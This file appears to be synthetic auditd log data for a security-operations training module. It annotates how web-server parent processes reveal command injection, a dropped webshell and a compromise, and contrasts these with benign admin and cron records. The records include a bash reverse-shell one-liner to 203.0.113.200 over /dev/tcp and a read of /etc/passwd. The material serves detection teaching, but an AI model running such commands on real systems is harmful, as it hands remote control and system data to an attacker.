@@ -1,0 +1,60 @@
+# SOC-200 Module 08 - SYNTHETIC auditd records as rendered by `ausearch -i` (interpreted). Fabricated.
+# web01 is invented; times are UTC and align with nginx-access.log. Contains benign admin activity AND
+# the RCE / webshell / reverse-shell chain. The decisive field is ppid -> parent = a web-server process.
+# Key reminder: uid=33 is www-data on Debian; auid=unset means "no login session behind this process".
+# ------------------------------------------------------------------------------------------------
+
+# --- benign: an administrator runs a command inside a real login session (note the real auid) ---
+----
+time->Wed Nov 20 08:15:02 2026
+type=SYSCALL  syscall=execve success=yes ppid=2990 pid=3050 auid=1000 uid=1000 gid=1000 comm="ls" exe="/usr/bin/ls" key="exec"
+type=EXECVE   argc=2 a0="ls" a1="-la"
+type=PROCTITLE proctitle=ls -la
+# parent 2990 = bash (login shell of user 'deploy', auid=1000). Normal interactive admin. Not an alert.
+
+# --- benign: php-fpm serving a page normally - NO child process is spawned, so no execve appears ---
+#     (there is nothing to show here: a healthy web server forks workers and serves files.)
+
+# --- RCE: command injection via search.php. parent 711 = php-fpm. uid=33 www-data. auid=unset. ---
+----
+time->Wed Nov 20 09:42:30 2026
+type=SYSCALL  syscall=execve success=yes ppid=711 pid=5120 auid=4294967295 uid=33 gid=33 comm="sh" exe="/usr/bin/dash" key="exec"
+type=EXECVE   argc=3 a0="sh" a1="-c" a2="id"
+type=PROCTITLE proctitle=sh -c id
+# *** php-fpm (ppid 711) spawned a shell running `id`. A web server does not run shell commands. RCE. ***
+
+# --- webshell in use: each request to /uploads/status.php re-spawns a command, parent still php-fpm ---
+----
+time->Wed Nov 20 09:43:11 2026
+type=SYSCALL  syscall=execve success=yes ppid=711 pid=5140 auid=4294967295 uid=33 gid=33 comm="id" exe="/usr/bin/id" key="exec"
+type=EXECVE   argc=1 a0="id"
+type=PROCTITLE proctitle=id
+----
+time->Wed Nov 20 09:44:05 2026
+type=SYSCALL  syscall=execve success=yes ppid=711 pid=5188 auid=4294967295 uid=33 gid=33 comm="cat" exe="/usr/bin/cat" key="exec"
+type=EXECVE   argc=2 a0="cat" a1="/etc/passwd"
+type=PROCTITLE proctitle=cat /etc/passwd
+
+# --- web-root FILE write (from the `-w /var/www -p wa` watch): the webshell being dropped ---
+----
+time->Wed Nov 20 09:42:48 2026
+type=SYSCALL  syscall=openat success=yes ppid=711 pid=5131 auid=4294967295 uid=33 gid=33 comm="php-fpm" exe="/usr/sbin/php-fpm8.2" key="webroot"
+type=PATH     name="/var/www/html/uploads/status.php" nametype=CREATE
+type=PROCTITLE proctitle=php-fpm: pool www
+# *** a NEW .php file written under the web root by php-fpm, in a normally-static uploads/ dir.         ***
+
+# --- reverse shell: php-fpm child spawns bash -i wired to /dev/tcp (T1059.004). Correlate with ss. ---
+----
+time->Wed Nov 20 09:44:30 2026
+type=SYSCALL  syscall=execve success=yes ppid=711 pid=5205 auid=4294967295 uid=33 gid=33 comm="bash" exe="/usr/bin/bash" key="exec"
+type=EXECVE   argc=3 a0="bash" a1="-c" a2="bash -i >& /dev/tcp/203.0.113.200/4444 0>&1"
+type=PROCTITLE proctitle=bash -c bash -i >& /dev/tcp/203.0.113.200/4444 0>&1
+# *** shell interpreter with an outbound /dev/tcp callback, www-data/auid=unset, web-server parent.     ***
+
+# --- benign cron job for contrast: real auid-less system context but parent is cron, child is logrotate ---
+----
+time->Wed Nov 20 09:45:00 2026
+type=SYSCALL  syscall=execve success=yes ppid=905 pid=5240 auid=0 uid=0 gid=0 comm="logrotate" exe="/usr/sbin/logrotate" key="exec"
+type=EXECVE   argc=2 a0="/usr/sbin/logrotate" a1="/etc/logrotate.conf"
+type=PROCTITLE proctitle=/usr/sbin/logrotate /etc/logrotate.conf
+# parent 905 = cron. Scheduled maintenance as root. Expected. Not a web-server parent. Not an alert.
